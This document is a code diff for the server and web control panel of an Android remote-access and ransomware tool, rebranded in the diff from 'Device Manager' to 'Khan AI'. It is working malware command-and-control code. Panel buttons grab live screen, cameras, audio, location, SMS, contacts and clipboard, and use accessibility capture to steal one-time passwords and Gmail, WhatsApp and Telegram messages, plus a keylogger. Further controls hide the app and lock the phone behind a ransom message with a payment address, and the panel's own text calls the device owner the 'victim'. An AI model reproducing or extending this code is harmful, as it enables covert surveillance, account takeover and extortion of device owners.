@@ -1,17 +1,12 @@
 #!/usr/bin/env python3
 """
-Device Manager — premium admin panel + key generator
+Khan AI — server + premium admin panel
 Files: keys.json (5-digit keys), ransom.json (lock screen text)
-
-Run:
-  pip install -r requirements.txt
-  python app.py
-  → http://127.0.0.1:8000/
 """
 import os, json, secrets, asyncio, datetime, socket
 from pathlib import Path
 from fastapi import FastAPI, WebSocket, WebSocketDisconnect
-from fastapi.responses import HTMLResponse, JSONResponse
+from fastapi.responses import HTMLResponse
 from fastapi.middleware.cors import CORSMiddleware
 import uvicorn
 
@@ -28,31 +23,23 @@ def _now(): return datetime.datetime.now(datetime.timezone.utc).isoformat()
 
 def load_keys():
     global KEYS
-    if not KEYS_FILE.exists():
-        KEYS = {}; save_keys(); return
+    if not KEYS_FILE.exists(): KEYS = {}; save_keys(); return
     try:
         raw = json.loads(KEYS_FILE.read_text())
-        if "keys" in raw and isinstance(raw["keys"], dict):
-            KEYS = raw["keys"]
+        if "keys" in raw and isinstance(raw["keys"], dict): KEYS = raw["keys"]
         elif "keys" in raw and isinstance(raw["keys"], list):
             KEYS = {str(k): {"created": _now(), "active": True, "note": ""} for k in raw["keys"]}
-        else:
-            KEYS = {}
-    except Exception as e:
-        print(f"[keys] load failed: {e}"); KEYS = {}
+        else: KEYS = {}
+    except Exception: KEYS = {}
     for k, v in list(KEYS.items()):
-        if not isinstance(v, dict):
-            KEYS[k] = {"created": _now(), "active": True, "note": ""}
+        if not isinstance(v, dict): KEYS[k] = {"created": _now(), "active": True, "note": ""}
         else:
             v.setdefault("created", _now()); v.setdefault("active", True); v.setdefault("note", "")
     save_keys()
 
 def save_keys():
-    try:
-        KEYS_FILE.write_text(json.dumps(
-            {"keys": KEYS, "meta": {"last_saved": _now()}}, indent=2))
-    except Exception as e:
-        print(f"[keys] save failed: {e}")
+    try: KEYS_FILE.write_text(json.dumps({"keys": KEYS, "meta": {"last_saved": _now()}}, indent=2))
+    except Exception: pass
 
 def generate_key(note: str = "") -> str:
     for _ in range(500):
@@ -94,7 +81,7 @@ def load_ransom():
 
 def save_ransom():
     try: RANSOM_FILE.write_text(json.dumps(RANSOM, indent=2))
-    except Exception as e: print(f"[ransom] save failed: {e}")
+    except Exception: pass
 
 load_keys(); load_ransom()
 
@@ -139,8 +126,7 @@ async def api_ransom_get(): return RANSOM
 async def api_ransom_set(body: dict):
     changed = False
     for f in ("msg", "addr", "tg"):
-        if f in body and isinstance(body[f], str):
-            RANSOM[f] = body[f]; changed = True
+        if f in body and isinstance(body[f], str): RANSOM[f] = body[f]; changed = True
     if changed:
         save_ransom(); await broadcast({"type": "ransom_update", **RANSOM})
     return {"ok": True, **RANSOM}
@@ -167,7 +153,6 @@ async def device_ws(ws: WebSocket, device_id: str):
     nm = (hello.get("name") or "").strip() or device_id
     DEVICES[device_id] = ws; DEVICE_NAMES[device_id] = nm
     DEVICE_IPS[device_id] = ip; DEVICE_KEYS[device_id] = token
-    print(f"[device] connect {device_id} ({nm}) from {ip} key={token}")
 
     try:
         await ws.send_text(json.dumps({"type": "welcome"}))
@@ -187,7 +172,6 @@ async def device_ws(ws: WebSocket, device_id: str):
             if len(COMMAND_LOG) > 500: del COMMAND_LOG[:250]
             await broadcast(entry)
     except WebSocketDisconnect:
-        print(f"[device] disconnect {device_id}")
         DEVICES.pop(device_id, None); DEVICE_NAMES.pop(device_id, None)
         DEVICE_IPS.pop(device_id, None); DEVICE_KEYS.pop(device_id, None)
         await broadcast({"type": "device_offline", "device_id": device_id})
@@ -205,10 +189,8 @@ async def admin_ws(ws: WebSocket, key: str):
         while True:
             data = json.loads(await ws.receive_text())
             t = data.get("device_id")
-            if t in DEVICES:
-                await DEVICES[t].send_text(json.dumps(data))
-            else:
-                await ws.send_text(json.dumps({"type": "error", "msg": f"device offline: {t}"}))
+            if t in DEVICES: await DEVICES[t].send_text(json.dumps(data))
+            else: await ws.send_text(json.dumps({"type": "error", "msg": f"device offline: {t}"}))
     except WebSocketDisconnect:
         if ws in ADMIN_SOCKETS: ADMIN_SOCKETS.remove(ws)
 
@@ -224,15 +206,14 @@ PANEL_HTML = r"""<!doctype html>
 <html lang="en"><head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
-<title>Device Manager — Premium</title>
+<title>Khan AI — Control</title>
 <style>
 :root{
   --bg:#070912; --bg2:#0d1220; --card:#141b2e; --card2:#1a2338;
-  --border:#243049; --border2:#2d3a55;
-  --text:#e8eefc; --text2:#8fa3c9; --text3:#64748b;
+  --border:#243049; --text:#e8eefc; --text2:#8fa3c9;
   --green:#22c55e; --green-bg:#0f2d1f;
   --blue:#3b82f6; --amber:#f59e0b; --red:#ef4444; --purple:#a855f7;
-  --grad1:linear-gradient(135deg,#6366f1,#8b5cf6);
+  --grad1:linear-gradient(135deg,#6366f1,#a855f7);
   --grad2:linear-gradient(135deg,#22c55e,#16a34a);
   --grad3:linear-gradient(135deg,#f59e0b,#ea580c);
   --grad5:linear-gradient(135deg,#3b82f6,#2563eb);
@@ -240,13 +221,11 @@ PANEL_HTML = r"""<!doctype html>
   --r:14px;
 }
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-html,body{margin:0;padding:0}
 body{background:var(--bg);color:var(--text);font-family:-apple-system,system-ui,'Segoe UI',Roboto,sans-serif;
-  font-size:14px;line-height:1.5;min-height:100vh;
-  background-image:radial-gradient(ellipse at top,#1e1b4b 0%,transparent 60%),
-                   radial-gradient(ellipse at bottom right,#0f172a 0%,transparent 60%);}
+  font-size:14px;line-height:1.5;min-height:100vh;margin:0;
+  background-image:radial-gradient(ellipse at top,#2e1065 0%,transparent 60%),
+                   radial-gradient(ellipse at bottom right,#1e1b4b 0%,transparent 60%);}
 .wrap{max-width:1080px;margin:0 auto;padding:16px 14px 80px}
-
 .overlay{position:fixed;inset:0;background:rgba(7,9,18,.96);backdrop-filter:blur(20px);
   display:flex;align-items:center;justify-content:center;padding:20px;z-index:100;overflow:auto}
 .kbox{background:var(--card);border:1px solid var(--border);border-radius:24px;
@@ -259,8 +238,8 @@ body{background:var(--bg);color:var(--text);font-family:-apple-system,system-ui,
   color:var(--text2);font-weight:700;margin:16px 0 8px}
 .kbox input{width:100%;padding:14px;background:var(--bg2);color:var(--text);
   border:1.5px solid var(--border);border-radius:12px;font-size:20px;font-family:ui-monospace,monospace;
-  letter-spacing:8px;text-align:center;font-weight:700;transition:all .2s;outline:none}
-.kbox input:focus{border-color:var(--green);box-shadow:0 0 0 3px rgba(34,197,94,.15)}
+  letter-spacing:8px;text-align:center;font-weight:700;outline:none}
+.kbox input:focus{border-color:var(--purple);box-shadow:0 0 0 3px rgba(168,85,247,.15)}
 .kbtn{width:100%;padding:14px;border:0;border-radius:12px;font-weight:700;font-size:14px;
   cursor:pointer;transition:all .15s;font-family:inherit;display:flex;align-items:center;
   justify-content:center;gap:8px;margin-top:8px}
@@ -277,9 +256,8 @@ body{background:var(--bg);color:var(--text);font-family:-apple-system,system-ui,
 .krow{display:flex;gap:8px}
 .krow button{flex:1;padding:10px;border:0;border-radius:10px;font-size:12px;
   font-weight:700;cursor:pointer;font-family:inherit;transition:all .15s}
-.krow button:active{transform:scale(.96)}
 .btn-copy{background:rgba(255,255,255,.1);color:#fff;border:1px solid var(--border)!important}
-.btn-use{background:var(--grad2);color:#fff;box-shadow:0 4px 12px rgba(34,197,94,.3)}
+.btn-use{background:var(--grad2);color:#fff}
 .err{color:var(--red);font-size:12px;margin-top:10px;text-align:center;min-height:16px;font-weight:600}
 .keylist{margin-top:12px;max-height:200px;overflow:auto}
 .keylist .kr{display:flex;justify-content:space-between;align-items:center;
@@ -292,19 +270,16 @@ body{background:var(--bg);color:var(--text);font-family:-apple-system,system-ui,
 .keylist .kr .st.r{background:rgba(239,68,68,.15);color:#fca5a5}
 .keylist .kr button{background:transparent;border:1px solid var(--border);color:var(--text2);
   padding:3px 8px;border-radius:6px;font-size:10px;cursor:pointer;margin-left:4px;font-family:inherit}
-.keylist .kr button:hover{background:var(--card);color:var(--text)}
 
 .topbar{display:flex;justify-content:space-between;align-items:center;
   padding:12px 16px;background:var(--card);border:1px solid var(--border);
   border-radius:var(--r);margin-bottom:16px;flex-wrap:wrap;gap:8px;box-shadow:var(--shadow)}
 .topbar .key-info{display:flex;align-items:center;gap:10px;font-size:11px}
-.topbar .key-lbl{color:var(--text2);text-transform:uppercase;letter-spacing:.5px;font-weight:700}
-.topbar .key-val{color:var(--green);font-family:ui-monospace,monospace;font-size:18px;
+.topbar .key-lbl{color:var(--text2);text-transform:uppercase;font-weight:700}
+.topbar .key-val{color:var(--purple);font-family:ui-monospace,monospace;font-size:18px;
   font-weight:800;letter-spacing:3px}
 .topbar button{background:var(--bg2);border:1px solid var(--border);color:var(--text2);
-  padding:6px 12px;border-radius:8px;font-size:11px;cursor:pointer;font-family:inherit;
-  font-weight:600;transition:all .15s}
-.topbar button:hover{background:var(--card2);color:var(--text)}
+  padding:6px 12px;border-radius:8px;font-size:11px;cursor:pointer;font-weight:600}
 
 .hero{text-align:center;padding:12px 0 20px}
 .hero h1{margin:0;font-size:24px;font-weight:800;
@@ -318,10 +293,9 @@ body{background:var(--bg);color:var(--text);font-family:-apple-system,system-ui,
 .devbar select{width:100%;padding:12px 14px;background:var(--bg2);color:var(--text);
   border:1.5px solid var(--border);border-radius:10px;font-size:14px;
   font-family:ui-monospace,monospace;font-weight:600;cursor:pointer;outline:none}
-.devbar select:focus{border-color:var(--blue)}
 .devbar .status{font-size:12px;font-weight:700;margin-left:10px}
 .devbar .status.online{color:var(--green)}
-.devbar .status.offline{color:var(--text3)}
+.devbar .status.offline{color:var(--text2)}
 
 .sec-title{display:flex;align-items:center;gap:8px;font-size:12px;font-weight:700;
   color:var(--text2);text-transform:uppercase;letter-spacing:1.2px;
@@ -348,9 +322,7 @@ body{background:var(--bg);color:var(--text);font-family:-apple-system,system-ui,
 
 .row2{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-top:8px}
 .row2 button{padding:16px;border:0;border-radius:12px;font-size:12px;
-  font-weight:800;cursor:pointer;font-family:inherit;color:#fff;
-  transition:all .15s;box-shadow:0 4px 12px rgba(0,0,0,.3)}
-.row2 button:active{transform:scale(.96)}
+  font-weight:800;cursor:pointer;font-family:inherit;color:#fff;box-shadow:0 4px 12px rgba(0,0,0,.3)}
 .row2 .ring{background:var(--grad5)}
 .row2 .vib{background:var(--grad2)}
 .row2 .lock{background:var(--grad3)}
@@ -358,17 +330,13 @@ body{background:var(--bg);color:var(--text);font-family:-apple-system,system-ui,
 .row-special{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:8px}
 .row-special button{padding:16px;border:0;border-radius:12px;font-size:13px;
   font-weight:800;cursor:pointer;font-family:inherit;color:#fff;
-  transition:all .15s;box-shadow:0 4px 16px rgba(0,0,0,.3);text-transform:uppercase;
-  letter-spacing:.5px}
-.row-special button:active{transform:scale(.96)}
+  box-shadow:0 4px 16px rgba(0,0,0,.3);text-transform:uppercase;letter-spacing:.5px}
 .row-special .unlock{background:var(--grad2)}
 .row-special .ransom{background:var(--grad3)}
 
 .log{background:var(--bg2);border:1px solid var(--border);border-radius:var(--r);
   padding:14px;height:280px;overflow-y:auto;font-family:ui-monospace,monospace;
   font-size:12px;margin-top:14px;box-shadow:inset 0 2px 8px rgba(0,0,0,.3)}
-.log::-webkit-scrollbar{width:8px}
-.log::-webkit-scrollbar-thumb{background:var(--border);border-radius:4px}
 .log .ok{color:var(--green);white-space:pre-wrap;margin-bottom:10px;
   padding:8px 10px;background:rgba(34,197,94,.05);border-left:3px solid var(--green);
   border-radius:6px;line-height:1.5}
@@ -390,15 +358,13 @@ body{background:var(--bg);color:var(--text);font-family:-apple-system,system-ui,
 .box input,.box textarea{width:100%;padding:12px;background:var(--bg2);color:var(--text);
   border:1.5px solid var(--border);border-radius:10px;font-size:15px;
   font-family:ui-monospace,monospace;outline:none;margin-bottom:12px;resize:vertical}
-.box input:focus,.box textarea:focus{border-color:var(--green);box-shadow:0 0 0 3px rgba(34,197,94,.15)}
+.box input:focus,.box textarea:focus{border-color:var(--purple);box-shadow:0 0 0 3px rgba(168,85,247,.15)}
 .box textarea{min-height:90px;font-size:12px;line-height:1.5}
 .box .acts{display:flex;justify-content:flex-end;gap:8px;margin-top:8px}
 .box button{padding:10px 20px;border:0;border-radius:10px;background:var(--bg2);
   color:var(--text);cursor:pointer;font-weight:700;font-size:13px;font-family:inherit;
-  transition:all .15s;border:1px solid var(--border)}
-.box button:hover{background:var(--card2)}
-.box button.primary{background:var(--grad2);color:#fff;border:0;
-  box-shadow:0 4px 12px rgba(34,197,94,.3)}
+  border:1px solid var(--border)}
+.box button.primary{background:var(--grad2);color:#fff;border:0}
 
 .live-modal .box{max-width:860px;width:96vw}
 .live-body{background:#000;border-radius:12px;padding:12px;min-height:280px;
@@ -418,7 +384,7 @@ body{background:var(--bg);color:var(--text);font-family:-apple-system,system-ui,
 .section-box h4{margin:0 0 10px;font-size:11px;color:var(--text2);
   text-transform:uppercase;letter-spacing:1.2px;font-weight:800;
   display:flex;align-items:center;gap:8px}
-.section-box h4::before{content:'';width:4px;height:14px;background:var(--green);border-radius:2px}
+.section-box h4::before{content:'';width:4px;height:14px;background:var(--purple);border-radius:2px}
 .section-box .item{background:var(--bg2);border-radius:10px;padding:10px 12px;
   margin-bottom:8px;font-size:12px;border-left:3px solid var(--green);
   line-height:1.5;word-break:break-word}
@@ -427,19 +393,23 @@ body{background:var(--bg);color:var(--text);font-family:-apple-system,system-ui,
   font-family:ui-monospace,monospace;font-size:10px}
 .section-box .item .otp-val{color:var(--green);font-family:ui-monospace,monospace;
   font-size:18px;font-weight:800;letter-spacing:2px;margin:0 6px}
+.json-pre{background:var(--bg2);padding:12px;border-radius:10px;max-height:300px;
+  overflow:auto;font-family:ui-monospace,monospace;font-size:11px;color:var(--green);
+  border:1px solid var(--border);white-space:pre-wrap;word-break:break-word;margin:0}
+.copy-btn{background:var(--grad1);color:#fff;border:0;padding:8px 16px;border-radius:8px;
+  cursor:pointer;font-size:12px;font-weight:700;font-family:inherit}
+.copy-btn:hover{opacity:.9}
 
 .gallery{display:grid;grid-template-columns:repeat(auto-fill,minmax(100px,1fr));gap:8px}
 .gallery .photo-item{position:relative;cursor:pointer;border-radius:10px;overflow:hidden;
-  border:1px solid var(--border);transition:all .15s}
-.gallery .photo-item:hover{border-color:var(--green);transform:scale(1.03)}
+  border:1px solid var(--border)}
 .gallery img{width:100%;height:100px;object-fit:cover;display:block;background:#111}
 .gallery .photo-item small{position:absolute;bottom:0;left:0;right:0;
   background:linear-gradient(transparent,rgba(0,0,0,.9));font-size:9px;
   padding:8px 6px 3px;color:#fff;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
 
-.fullview{max-width:90vw;max-height:90vh;border-radius:12px;box-shadow:0 20px 60px rgba(0,0,0,.8)}
+.fullview{max-width:90vw;max-height:90vh;border-radius:12px}
 audio{width:100%;margin-bottom:8px;border-radius:10px}
-
 .status-bar{text-align:center;font-size:12px;color:var(--text2);margin-top:16px;
   padding:10px;background:var(--card);border-radius:10px;border:1px solid var(--border);font-weight:600}
 .status-bar.connected{color:var(--green);border-color:var(--green);background:var(--green-bg)}
@@ -452,12 +422,11 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
 }
 </style></head><body>
 
-<!-- KEY SCREEN -->
 <div id="keyScreen" class="overlay">
   <div class="kbox">
-    <div class="logo">🛡️</div>
-    <h1>Device Manager</h1>
-    <div class="sub">Premium remote management</div>
+    <div class="logo">🤖</div>
+    <h1>Khan AI</h1>
+    <div class="sub">AI-powered remote control</div>
 
     <button id="genBtn" class="kbtn green" onclick="genKey()">🎲 Generate New Key</button>
     <div id="genBox" class="genbox" style="display:none">
@@ -470,7 +439,7 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
     </div>
 
     <div id="keyListBox" style="display:none">
-      <label>Saved keys (keys.json)</label>
+      <label>Saved keys</label>
       <div class="keylist" id="keyList"></div>
     </div>
 
@@ -482,7 +451,6 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
   </div>
 </div>
 
-<!-- MAIN PANEL -->
 <div id="app" class="wrap" style="display:none">
 
   <div class="topbar">
@@ -494,10 +462,7 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
     <button onclick="changeKey()">Change Key</button>
   </div>
 
-  <div class="hero">
-    <h1>Admin Panel</h1>
-    <p>Real-time remote control</p>
-  </div>
+  <div class="hero"><h1>Khan AI</h1><p>Real-time device control</p></div>
 
   <div class="devbar">
     <span class="lbl">Connected Devices</span>
@@ -507,7 +472,6 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
     </div>
   </div>
 
-  <!-- LIVE VIEW -->
   <div class="sec-title purple"><span class="dot"></span>Live View</div>
   <div class="grid purple">
     <button onclick="startLive('live_screen_start','live_screen')"><span class="ico">📺</span>Live Screen</button>
@@ -520,54 +484,39 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
     <button onclick="openLiveView()"><span class="ico">👁️</span>Show Live</button>
   </div>
 
-  <!-- LOCATION & TRACKING -->
-  <div class="sec-title blue"><span class="dot"></span>Location & Tracking</div>
+  <div class="sec-title blue"><span class="dot"></span>Location & Info</div>
   <div class="grid blue">
     <button onclick="send('location')"><span class="ico">📍</span>Location</button>
-    <button onclick="send('wifi')"><span class="ico">📡</span>WiFi Info</button>
+    <button onclick="send('wifi')"><span class="ico">📡</span>WiFi</button>
     <button onclick="send('battery')"><span class="ico">🔋</span>Battery</button>
-    <button onclick="send('sim_info')"><span class="ico">📱</span>SIM Info</button>
-  </div>
-
-  <!-- CAMERA & SCREEN -->
-  <div class="sec-title blue"><span class="dot"></span>Camera & Screen</div>
-  <div class="grid blue">
+    <button onclick="send('sim_info')"><span class="ico">📱</span>SIM</button>
     <button onclick="send('screenshot')"><span class="ico">🖼️</span>Screenshot</button>
     <button onclick="send('front_cam')"><span class="ico">📸</span>Front Cam</button>
     <button onclick="send('back_cam')"><span class="ico">📷</span>Back Cam</button>
-    <button onclick="send('audio',{seconds:10})"><span class="ico">🎤</span>Record Audio</button>
+    <button onclick="send('audio',{seconds:10})"><span class="ico">🎤</span>Audio</button>
     <button onclick="send('gallery')"><span class="ico">🖼️</span>Gallery</button>
     <button onclick="send('clipboard')"><span class="ico">📋</span>Clipboard</button>
+    <button onclick="send('device')"><span class="ico">📱</span>Device</button>
+    <button onclick="send('apps')"><span class="ico">📦</span>Apps</button>
   </div>
 
-  <!-- MESSAGES & A11Y -->
-  <div class="sec-title green"><span class="dot"></span>Messages & Accessibility</div>
+  <div class="sec-title green"><span class="dot"></span>Messages & A11y</div>
   <div class="grid green">
     <button onclick="send('a11y_otps',{minutes:15})"><span class="ico">🔑</span>A11y OTPs</button>
-    <button onclick="send('a11y_messages',{minutes:15})"><span class="ico">💬</span>All Messages</button>
+    <button onclick="send('a11y_messages',{minutes:15})"><span class="ico">💬</span>Messages</button>
     <button onclick="send('a11y_gmail',{minutes:30})"><span class="ico">📧</span>Gmail</button>
     <button onclick="send('a11y_telegram',{minutes:30})"><span class="ico">✈️</span>Telegram</button>
     <button onclick="send('a11y_whatsapp',{minutes:30})"><span class="ico">💚</span>WhatsApp</button>
     <button onclick="send('a11y_keylog')"><span class="ico">⌨️</span>Keylog</button>
     <button onclick="send('otp')"><span class="ico">🔔</span>Notif OTP</button>
-    <button onclick="send('emails')"><span class="ico">📬</span>Emails (IMAP)</button>
+    <button onclick="send('emails')"><span class="ico">📬</span>Emails</button>
     <button onclick="send('sms')"><span class="ico">✉️</span>SMS</button>
-    <button onclick="send('calls')"><span class="ico">📞</span>Call Log</button>
+    <button onclick="send('calls')"><span class="ico">📞</span>Calls</button>
     <button onclick="send('contacts')"><span class="ico">👥</span>Contacts</button>
-    <button onclick="send('apps')"><span class="ico">📱</span>Apps</button>
-  </div>
-
-  <!-- ACCOUNT & PROFILE -->
-  <div class="sec-title green"><span class="dot"></span>Account & Profile</div>
-  <div class="grid green">
     <button onclick="send('profile')"><span class="ico">👤</span>Profile</button>
-    <button onclick="send('accounts')"><span class="ico">📧</span>Accounts</button>
-    <button onclick="send('device')"><span class="ico">📱</span>Device Info</button>
-    <button onclick="send('a11y_status')"><span class="ico">👁️</span>A11y Status</button>
   </div>
 
-  <!-- CONTROL -->
-  <div class="sec-title amber"><span class="dot"></span>Device Control</div>
+  <div class="sec-title amber"><span class="dot"></span>Control</div>
   <div class="grid amber">
     <button onclick="send('torch_on')"><span class="ico">🔦</span>Torch ON</button>
     <button onclick="send('torch_off')"><span class="ico">🌑</span>Torch OFF</button>
@@ -575,6 +524,8 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
     <button onclick="send('a11y_back')"><span class="ico">↩️</span>Back</button>
     <button onclick="send('a11y_recents')"><span class="ico">🗂️</span>Recents</button>
     <button onclick="send('a11y_notifications')"><span class="ico">🔔</span>Notifs</button>
+    <button onclick="send('hide_app')"><span class="ico">🕵️</span>Hide App</button>
+    <button onclick="send('unhide_app')"><span class="ico">👁️</span>Unhide App</button>
   </div>
   <div class="row2">
     <button class="ring" onclick="send('ring')">🔔 RING</button>
@@ -583,24 +534,30 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
   </div>
   <div class="row-special">
     <button class="unlock" onclick="send('unlock')">🔓 UNLOCK</button>
-    <button class="ransom" onclick="openRansom()">✏️ RANSOM MSG</button>
+    <button class="ransom" onclick="openRansom()">✏️ RANSOM</button>
   </div>
 
-  <!-- DATA SECTIONS -->
   <div class="section-box" id="a11yBox" style="display:none">
     <h4>A11y Capture</h4><div id="a11yList"></div>
   </div>
   <div class="section-box" id="otpBox" style="display:none">
-    <h4>OTP Notifications (last 5 min)</h4><div id="otpList"></div>
+    <h4>OTP Notifications</h4><div id="otpList"></div>
   </div>
   <div class="section-box" id="emailBox" style="display:none">
-    <h4>Emails (last 60 min)</h4><div id="emailList"></div>
+    <h4>Emails</h4><div id="emailList"></div>
+  </div>
+  <div class="section-box" id="contactsBox" style="display:none">
+    <h4>Contacts</h4>
+    <div style="display:flex;justify-content:flex-end;margin-bottom:8px">
+      <button class="copy-btn" onclick="copyContacts()">📋 Copy JSON</button>
+    </div>
+    <pre class="json-pre" id="contactsList"></pre>
   </div>
   <div class="section-box" id="galleryBox" style="display:none">
     <h4>Gallery</h4><div class="gallery" id="galleryGrid"></div>
   </div>
   <div class="section-box" id="audioBox" style="display:none">
-    <h4>Audio Recordings</h4><div id="audioList"></div>
+    <h4>Audio</h4><div id="audioList"></div>
   </div>
   <div class="section-box" id="profileBox" style="display:none">
     <h4>Profile</h4><div id="profileContent"></div>
@@ -609,27 +566,25 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
   <div class="sec-title"><span class="dot"></span>Command Status</div>
   <div id="log" class="log"></div>
 
-  <!-- LOCK MODAL -->
   <div class="modal" id="lockModal"><div class="box">
     <h3>🔒 Lock Device</h3>
-    <p>Enter password to lock the device. Victim needs this password to unlock.</p>
+    <p>Enter password. Victim needs this to unlock.</p>
     <div class="skull">☠️</div>
-    <input id="lockPw" placeholder="Enter password" autocomplete="off"/>
+    <input id="lockPw" placeholder="Enter password"/>
     <div class="acts">
       <button onclick="closeLock()">Cancel</button>
       <button class="primary" onclick="confirmLock()">LOCK</button>
     </div>
   </div></div>
 
-  <!-- RANSOM MODAL -->
   <div class="modal" id="ransomModal"><div class="box">
     <h3>✏️ Ransom Message</h3>
-    <p>Shown on victim's locked screen. Saved to ransom.json + pushed to all devices.</p>
+    <p>Shown on victim's locked screen. Saved + pushed to all devices.</p>
     <label style="display:block;font-size:11px;color:#8fa3c9;font-weight:700;margin-bottom:6px">Message</label>
     <textarea id="ransomMsg"></textarea>
-    <label style="display:block;font-size:11px;color:#8fa3c9;font-weight:700;margin-bottom:6px">Payment address</label>
+    <label style="display:block;font-size:11px;color:#8fa3c9;font-weight:700;margin-bottom:6px">Address</label>
     <input id="ransomAddr" style="text-align:left;letter-spacing:0;font-size:13px"/>
-    <label style="display:block;font-size:11px;color:#8fa3c9;font-weight:700;margin-bottom:6px">Telegram link</label>
+    <label style="display:block;font-size:11px;color:#8fa3c9;font-weight:700;margin-bottom:6px">Telegram</label>
     <input id="ransomTg" style="text-align:left;letter-spacing:0;font-size:13px"/>
     <div class="acts">
       <button onclick="closeRansom()">Cancel</button>
@@ -637,399 +592,134 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
     </div>
   </div></div>
 
-  <!-- LIVE MODAL -->
   <div class="modal live-modal" id="liveModal"><div class="box">
     <h3 id="liveTitle">Live View</h3>
     <div class="live-body">
-      <div class="live-placeholder" id="livePlaceholder">Waiting for frames…</div>
+      <div class="live-placeholder" id="livePlaceholder">Waiting for frames...</div>
       <img id="liveImg" class="live-img" src=""/>
       <div class="live-text" id="liveText"></div>
     </div>
     <div class="live-stat" id="liveStat"></div>
-    <div class="acts">
-      <button onclick="closeLive()">Close</button>
-    </div>
+    <div class="acts"><button onclick="closeLive()">Close</button></div>
   </div></div>
 
-  <!-- PHOTO MODAL -->
   <div class="modal" id="photoModal"><div><img id="photoImg" class="fullview" src=""/></div></div>
 
   <div class="status-bar" id="conn">not connected</div>
 </div>
 
 <script>
-const KEY_STORE = 'dm_admin_key_v1';
-const logEl = document.getElementById('log');
-const devSel = document.getElementById('dev');
-const statusEl = document.getElementById('status');
-const connEl = document.getElementById('conn');
-let selected = null, devices = new Map(), ws, currentKey = null, retryTimer = null;
+const KEY_STORE='khan_admin_key_v1';
+const logEl=document.getElementById('log'),devSel=document.getElementById('dev'),statusEl=document.getElementById('status'),connEl=document.getElementById('conn');
+let selected=null,devices=new Map(),ws,currentKey=null,retryTimer=null,liveActive=null,liveFrameCount=0;
+let lastContacts='';
 
-// ─── KEY GEN ────────────────────────────────
-async function genKey() {
-  const btn = document.getElementById('genBtn');
-  btn.disabled = true; btn.textContent = 'Generating...';
-  try {
-    const r = await fetch('/api/keys/generate', {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({note:''})});
-    const d = await r.json();
-    document.getElementById('genKeyVal').textContent = d.key;
-    document.getElementById('genBox').style.display = 'block';
-    document.getElementById('keyErr').textContent = '';
-    document.getElementById('manualKey').value = d.key;
-    refreshKeyList();
-  } catch (e) {
-    document.getElementById('keyErr').textContent = 'failed: ' + e.message;
-  } finally {
-    btn.disabled = false; btn.textContent = '🎲 Generate Another';
-  }
-}
-function copyGenKey() {
-  const k = document.getElementById('genKeyVal').textContent;
-  navigator.clipboard.writeText(k).then(() => {
-    const e = document.getElementById('keyErr');
-    e.style.color = '#22c55e'; e.textContent = '✓ Copied: ' + k;
-    setTimeout(() => { e.textContent = ''; e.style.color = '#ef4444'; }, 2000);
-  });
-}
-function useGenKey() {
-  const k = document.getElementById('genKeyVal').textContent;
-  if (!/^\d{5}$/.test(k)) return;
-  localStorage.setItem(KEY_STORE, k); startPanel(k);
+async function genKey(){const b=document.getElementById('genBtn');b.disabled=true;b.textContent='Generating...';try{const r=await fetch('/api/keys/generate',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({note:''})});const d=await r.json();document.getElementById('genKeyVal').textContent=d.key;document.getElementById('genBox').style.display='block';document.getElementById('keyErr').textContent='';document.getElementById('manualKey').value=d.key;refreshKeyList();}catch(e){document.getElementById('keyErr').textContent='Failed: '+e.message;}finally{b.disabled=false;b.textContent='🎲 Generate Another';}}
+function copyGenKey(){navigator.clipboard.writeText(document.getElementById('genKeyVal').textContent).then(()=>{const e=document.getElementById('keyErr');e.style.color='#22c55e';e.textContent='✓ Copied';setTimeout(()=>{e.textContent='';e.style.color='#ef4444';},1500);});}
+function useGenKey(){const k=document.getElementById('genKeyVal').textContent;if(!/^\d{5}$/.test(k))return;localStorage.setItem(KEY_STORE,k);startPanel(k);}
+async function refreshKeyList(){try{const r=await fetch('/api/keys');const d=await r.json();const box=document.getElementById('keyListBox'),el=document.getElementById('keyList');if(!d.keys||!d.keys.length){box.style.display='none';return;}box.style.display='block';el.innerHTML=d.keys.slice().reverse().map(x=>{const st=x.active?'<span class="st a">active</span>':'<span class="st r">revoked</span>';return `<div class="kr"><span class="k">${esc(x.key)}</span>${st}<span style="flex:1"></span><button onclick="selectKey('${esc(x.key)}')">use</button><button onclick="revokeKey('${esc(x.key)}')">revoke</button><button onclick="delKey('${esc(x.key)}')">del</button></div>`;}).join('');}catch(e){}}
+function selectKey(k){document.getElementById('manualKey').value=k;useManualKey();}
+async function revokeKey(k){if(!confirm('Revoke '+k+'?'))return;await fetch('/api/keys/revoke',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({key:k})});refreshKeyList();}
+async function delKey(k){if(!confirm('Delete '+k+'?'))return;await fetch('/api/keys/delete',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({key:k})});refreshKeyList();}
+async function useManualKey(){const k=document.getElementById('manualKey').value.trim();if(!/^\d{5}$/.test(k)){document.getElementById('keyErr').textContent='Key must be 5 digits';return;}const r=await fetch('/api/keys/validate',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({key:k})});const d=await r.json();if(!d.valid){document.getElementById('keyErr').textContent='Invalid key';return;}localStorage.setItem(KEY_STORE,k);startPanel(k);}
+
+function startPanel(k){currentKey=k;document.getElementById('keyScreen').style.display='none';document.getElementById('app').style.display='block';document.getElementById('currentKey').textContent=k;connect();}
